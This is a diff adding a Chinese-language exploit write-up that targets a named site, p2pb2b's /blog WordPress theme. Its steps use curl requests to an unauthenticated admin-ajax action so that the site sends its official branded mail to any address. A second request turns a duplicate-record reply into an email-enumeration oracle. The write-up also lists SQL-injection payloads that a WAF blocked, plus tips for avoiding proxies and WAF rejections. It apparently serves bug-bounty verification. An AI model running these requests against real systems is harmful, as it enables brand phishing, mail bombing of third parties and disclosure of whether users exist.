@@ -1,0 +1,84 @@
+# p2pb2b /blog WordPress 主题 nopriv send_email_to_user —— 未认证任意收件人发信 + 重复记录 oracle
+
+## 前置条件
+- 目标为 WordPress，`/blog/` 启用主题（指纹：`/blog/wp-content/themes/<theme>/` 可达；本例 v2.0）
+- 零账号、零 Cookie、零 nonce、无验证码
+- 一个验证者可控收件邮箱（mail.tm / euploading.com 等一次性邮箱）
+- 执行机有系统代理时必须 `curl --noproxy '*'` 直连；走平台代理到该站容易 TLS 挂起或回包被改写，会得出假阴性
+
+## 步骤 1：定性（nopriv action 是否可达）
+```bash
+H='https://<host>'
+UA='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36'
+MAIL='<self-controlled@example.tld>'
+
+curl -sS --noproxy '*' -m 25 -A "$UA" \
+  -X POST "$H/blog/wp-admin/admin-ajax.php" \
+  -H 'Content-Type: application/x-www-form-urlencoded' \
+  --data-urlencode 'action=send_email_to_user' \
+  --data-urlencode 'name=QA-PROBE-1' \
+  --data-urlencode "email=$MAIL" \
+  --data-urlencode 'proj=QA-test-1' \
+  -w '\n%{http_code} %{size_download}\n'
+```
+期望：
+```
+HTTP/1.1 200
+Content-Type: application/json
+
+{"result":"sent"}      # 17 字节
+```
+
+对照（证明 admin-ajax 路由正常、不是兜底页面）：
+```bash
+curl -sS --noproxy '*' -o - -w '%{http_code}\n' -X POST "$H/blog/wp-admin/admin-ajax.php" \
+  --data 'action=this_action_does_not_exist'
+# 期望 HTTP 400，body "0"
+```
+
+## 步骤 2：收信侧验证（证明官方发信通道真投递）
+拿步骤 1 用的自控邮箱到 mail.tm 收件箱取值：
+```bash
+# 建箱（若尚未建）
+curl -sS -H 'Content-Type: application/json' \
+  -d '{"address":"'"$MAIL"'","password":"P@ssw0rd-Art3x"}' \
+  https://api.mail.tm/accounts
+# 取 token
+TOKEN=$(curl -sS -H 'Content-Type: application/json' \
+  -d '{"address":"'"$MAIL"'","password":"P@ssw0rd-Art3x"}' \
+  https://api.mail.tm/token | python3 -c 'import sys,json;print(json.load(sys.stdin)["token"])')
+# 读信
+curl -sS -H "Authorization: Bearer $TOKEN" https://api.mail.tm/messages | python3 -m json.tool
+```
+判据：`from.address` 为目标官方发信地址（本例 `ListingP2B@<目标域>`），`subject` 为官方文案（本例 "Download P2B Listing Research"），msgid 形如 `<xxx@sendpulse.me>`（说明经 SendPulse 第三方发信平台投递）。收到即证明：未认证攻击者可指定任意收件人，让站点用官品牌身份发信。
+
+## 步骤 3：存在性 oracle（服务端存了表单记录）
+把同一 email 原样再提交一次：
+```bash
+curl -sS --noproxy '*' -m 25 -X POST "$H/blog/wp-admin/admin-ajax.php" \
+  -H 'Content-Type: application/x-www-form-urlencoded' \
+  --data "action=send_email_to_user&name=QA-PROBE-1&email=$MAIL&proj=QA-test-1"
+```
+期望：`{"result":"Duplicate data"}`（27 字节）。
+
+三态速查：
+| 响应 | 含义 |
+|---|---|
+| `{"result":"sent"}` 17B | 首次投递成功（该邮箱未在该表单留过） |
+| `{"result":"Duplicate data"}` 27B | 该邮箱已存在表单记录（oracle 命中） |
+| HTTP 400 `0` | action 不存在/路由异常（别误判为阴性） |
+
+## 影响
+1. 未认证 + 无频控 + 任意收件人 ⇒ 以目标官方域名/品牌身份对第三方邮件轰炸、品牌钓鱼（邮件正文与发件人是真官方）。
+2. `Duplicate data` 二态 ⇒ 匿名枚举任意邮箱是否提交过该表单（留资/用户存在性侧信道）。
+3. 参数侧还可塞长字符串（name 3000 字符、含引号/换行/逗号照旧 200 sent），但不构成注入（见下）。
+
+## 已验证的阴性路线（不要再走）
+- SQL 注入：`SLEEP(5)`/`BENCHMARK(...)` 被 CF 直接 403（4546B 拦截页）；`SLE/**/EP(4)` 响应耗时 0.99s 与基线一致 ⇒ 不是 query parameter validation，不要按 SQLi 继续。
+- `name` 字段做超长/特殊字符注入：仅被原样接收，无报错回显。
+
+## 常见失败原因
+- 走平台代理/系统代理访问该站：TLS 挂起或响应被改写 → 误判为不可利用。必须 `--noproxy '*'`。
+- 用了站点已注册过的邮箱：可能落进不同分支，不要拿来当基线。
+- 忘了带 `Content-Type: application/x-www-form-urlencoded`：部分 WAF 会回 400/403。
+- 反复对同一真实用户邮箱发信 = 替目标做邮件轰炸，测试只用自控地址。
